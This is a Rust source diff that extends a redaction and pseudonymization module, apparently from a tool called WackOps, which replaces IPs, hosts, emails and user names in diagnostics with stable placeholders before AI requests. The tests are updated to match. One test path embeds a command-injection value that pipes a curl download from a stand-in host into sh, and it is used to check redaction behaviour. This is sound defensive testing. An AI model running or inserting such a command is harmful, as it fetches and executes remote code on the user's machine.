@@ -2,13 +2,13 @@ use chrono::Utc;
 use directories::BaseDirs;
 use regex::Regex;
 use serde_json::Value;
-use std::collections::{HashMap, VecDeque};
+use std::collections::{BTreeMap, HashMap, VecDeque};
 use std::fs::{self, File, OpenOptions};
 use std::io::Write;
 use std::path::{Path, PathBuf};
 use std::sync::{LazyLock, Mutex};
 use thiserror::Error;
-use wackops_domain::{DiagnosticsReport, RedactionStats};
+use wackops_domain::{DiagnosticsReport, HiddenName, RedactionStats};
 use zip::ZipWriter;
 use zip::write::SimpleFileOptions;
 
@@ -42,9 +42,8 @@ pub struct RedactionOptions {
 /// maps to the same placeholder across all attachments in a single AI request.
 #[derive(Debug, Clone, Default)]
 pub struct Pseudonymizer {
-    ips: HashMap<String, String>,
-    hosts: HashMap<String, String>,
-    emails: HashMap<String, String>,
+    /// For every kind of placeholder, the values and what stands for them.
+    kinds: BTreeMap<&'static str, HashMap<String, String>>,
 }
 
 impl Pseudonymizer {
@@ -52,33 +51,38 @@ impl Pseudonymizer {
         Self::default()
     }
 
-    fn map_ip(&mut self, ip: &str) -> String {
-        if let Some(existing) = self.ips.get(ip) {
-            return existing.clone();
+    /// Goes on with the placeholders of an earlier request, so that they keep their meaning.
+    pub fn continuing(names: &[HiddenName]) -> Self {
+        let mut pseudo = Self::new();
+        for name in names {
+            let of_kind = |kind: &&str| name.placeholder.starts_with(&format!("[{kind}_"));
+            if let Some(kind) = ["IP", "HOST", "EMAIL", "USER"].into_iter().find(of_kind) {
+                let values = pseudo.kinds.entry(kind).or_default();
+                values.insert(name.value.clone(), name.placeholder.clone());
+            }
         }
-        let next = format!("[IP_{}]", self.ips.len() + 1);
-        self.ips.insert(ip.to_string(), next.clone());
-        next
+        pseudo
     }
 
-    fn map_host(&mut self, host: &str) -> String {
-        let key = host.to_ascii_lowercase();
-        if let Some(existing) = self.hosts.get(&key) {
-            return existing.clone();
-        }
-        let next = format!("[HOST_{}]", self.hosts.len() + 1);
-        self.hosts.insert(key, next.clone());
-        next
+    /// What the placeholders stand for.
+    pub fn hidden_names(&self) -> Vec<HiddenName> {
+        let mut names: Vec<_> = self
+            .kinds
+            .values()
+            .flatten()
+            .map(|(value, placeholder)| HiddenName {
+                placeholder: placeholder.clone(),
+                value: value.clone(),
+            })
+            .collect();
+        names.sort_by(|a, b| a.placeholder.cmp(&b.placeholder));
+        names
     }
 
-    fn map_email(&mut self, email: &str) -> String {
-        let key = email.to_ascii_lowercase();
-        if let Some(existing) = self.emails.get(&key) {
-            return existing.clone();
-        }
-        let next = format!("[EMAIL_{}]", self.emails.len() + 1);
-        self.emails.insert(key, next.clone());
-        next
+    fn map(&mut self, kind: &'static str, value: String) -> String {
+        let values = self.kinds.entry(kind).or_default();
+        let next = format!("[{kind}_{}]", values.len() + 1);
+        values.entry(value).or_insert(next).clone()
     }
 }
 
@@ -218,7 +222,7 @@ fn is_already_redacted(val: &str) -> bool {
 
 static PLACEHOLDER_RE: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(
-        r"\[(?:REDACTED[A-Z_]*|(?:IP|HOST|EMAIL)_[0-9]+(?: of answer [0-9]+)?)\]|<(?:MASKED|BINARY_DATA_OMITTED)\b",
+        r"\[(?:REDACTED[A-Z_]*|(?:IP|HOST|EMAIL|USER)_[0-9]+)\]|[\\/]\[USER\]|<(?:MASKED|BINARY_DATA_OMITTED)\b",
     )
     .unwrap()
 });
@@ -493,7 +497,28 @@ fn redact_extra_prefixes(
     current
 }
 
-pub fn scrub_user_profile_paths(input: &str) -> String {
+/// Hides only what can be a name. Everything else stays visible to the AI: a log line could put a
+/// shell command here, which would come back in a suggested command.
+fn hide_user_names(input: &str, pseudo: &mut Pseudonymizer) -> String {
+    let mut out = input.to_string();
+    for path in [&WINDOWS_USER_PATH_RE, &UNIX_USER_PATH_RE] {
+        out = path
+            .replace_all(&out, |caps: &regex::Captures<'_>| {
+                let end = caps[2].find(|c: char| !c.is_alphanumeric() && !"._-".contains(c));
+                let name = caps[2][..end.unwrap_or(caps[2].len())].trim_end_matches('.');
+                if name.is_empty() {
+                    return caps[0].to_string();
+                }
+                let placeholder = pseudo.map("USER", name.to_string());
+                format!("{}{placeholder}{}", &caps[1], &caps[2][name.len()..])
+            })
+            .into_owned();
+    }
+    out
+}
+
+/// The profile of the user who runs WackOps can be somewhere else than in `Users`.
+fn scrub_own_profile_path(input: &str) -> String {
     let mut out = input.to_string();
     if let Ok(profile) = std::env::var("USERPROFILE")
         && !profile.is_empty()
@@ -502,6 +527,11 @@ pub fn scrub_user_profile_paths(input: &str) -> String {
         let slash = profile.replace('\\', "/");
         out = out.replace(&slash, "C:/Users/[USER]");
     }
+    out
+}
+
+pub fn scrub_user_profile_paths(input: &str) -> String {
+    let mut out = scrub_own_profile_path(input);
     out = WINDOWS_USER_PATH_RE
         .replace_all(&out, "${1}[USER]")
         .into_owned();
@@ -654,7 +684,7 @@ pub fn redact_text_with_stats(
     // 13. Optional deterministic network/PII pseudonymizer
     if opts.scrub_network_and_pii {
         let before_paths = s.clone();
-        s = scrub_user_profile_paths(&s);
+        s = scrub_own_profile_path(&hide_user_names(&s, pseudo));
         if s != before_paths {
             stats.ips_hosts_pii += 1;
         }
@@ -662,19 +692,19 @@ pub fn redact_text_with_stats(
         s = EMAIL_RE
             .replace_all(&s, |caps: &regex::Captures<'_>| {
                 pii_count += 1;
-                pseudo.map_email(&caps[0])
+                pseudo.map("EMAIL", caps[0].to_ascii_lowercase())
             })
             .into_owned();
         s = PRIVATE_IPV4_RE
             .replace_all(&s, |caps: &regex::Captures<'_>| {
                 pii_count += 1;
-                pseudo.map_ip(&caps[0])
+                pseudo.map("IP", caps[0].to_string())
             })
             .into_owned();
         s = PRIVATE_HOST_RE
             .replace_all(&s, |caps: &regex::Captures<'_>| {
                 pii_count += 1;
-                pseudo.map_host(&caps[0])
+                pseudo.map("HOST", caps[0].to_ascii_lowercase())
             })
             .into_owned();
         stats.ips_hosts_pii += pii_count;
@@ -1291,19 +1321,32 @@ mod tests {
         assert!(out.sanitized.contains("[IP_1]"));
         assert!(out.sanitized.contains("[HOST_1]"));
         assert!(out.sanitized.contains("[EMAIL_1]"));
-        assert!(out.sanitized.contains(r"C:\Users\[USER]"));
+        assert!(out.sanitized.contains(r"C:\Users\[USER_1]"));
         // Deterministic repeat of same IP
         assert_eq!(out.sanitized.matches("[IP_1]").count(), 2);
 
         for (path, masked) in [
-            ("/home/alice/.kube", "/home/[USER]/.kube"),
-            ("/Users/alice/go/src", "/Users/[USER]/go/src"),
+            ("/home/alice/.kube", "/home/[USER_1]/.kube"),
+            ("/Users/alice/go/src", "/Users/[USER_1]/go/src"),
             (
                 r#"{"log":"open \"/Users/alice\"","path":"C:\\Users\\alice","n":1}"#,
-                r#"{"log":"open \"/Users/[USER]\"","path":"C:\\Users\\[USER]","n":1}"#,
+                r#"{"log":"open \"/Users/[USER_1]\"","path":"C:\\Users\\[USER_1]","n":1}"#,
+            ),
+            (
+                "'/home/node', /home/node:ro, /home/node. (/home/)",
+                "'/home/[USER_2]', /home/[USER_2]:ro, /home/[USER_2]. (/home/)",
+            ),
+            (
+                "/home/$(curl${IFS}x.example|sh)z/a /home/node;id/a",
+                "/home/$(curl${IFS}x.example|sh)z/a /home/[USER_2];id/a",
+            ),
+            // An earlier answer goes through this again
+            (
+                "/home/[USER_1]/x /home/[USER]/x C:\\Users\\[USER_2]",
+                "/home/[USER_1]/x /home/[USER]/x C:\\Users\\[USER_2]",
             ),
             // Where a name with spaces ends is unknown, and the app says so (STILL_VISIBLE)
-            (r"C:\Users\John Smith", r"C:\Users\[USER] Smith"),
+            (r"C:\Users\John Smith", r"C:\Users\[USER_3] Smith"),
         ] {
             let out = redact_text_with_stats(path, &opts, &mut pseudo);
             assert_eq!(out.sanitized, masked);
@@ -1314,6 +1357,20 @@ mod tests {
             "pod api-0 in payments on worker-1, db.payments, api.example.com, 8.8.8.8, fd00::12";
         let out = redact_text_with_stats(visible, &opts, &mut pseudo);
         assert_eq!(out.sanitized, visible);
+
+        // The next request of a conversation goes on with the same placeholders
+        let mut next = Pseudonymizer::continuing(&pseudo.hidden_names());
+        assert_eq!(next.hidden_names(), pseudo.hidden_names());
+        let text = "10.9.9.9 10.42.0.15 new.svc alice@example.com bob@example.com /home/node/x";
+        let out = redact_text_with_stats(text, &opts, &mut next);
+        let expected = "[IP_2] [IP_1] [HOST_2] [EMAIL_1] [EMAIL_2] /home/[USER_2]/x";
+        assert_eq!(out.sanitized, expected);
+
+        // A draft must not write one into the cluster
+        for text in ["/home/[USER_1]/x", "/home/[USER]/x", "[EMAIL_1]", "[IP_2]"] {
+            assert!(has_placeholder(text), "{text}");
+        }
+        assert!(!has_placeholder("[USER]"));
         let label = serde_json::json!({ "team.acme.internal/owner": "db.acme.internal" });
         let out = redact_json_value_with_stats(&label, &opts, &mut pseudo).sanitized;
         assert_eq!(out["team.acme.internal/owner"], "[HOST_2]");
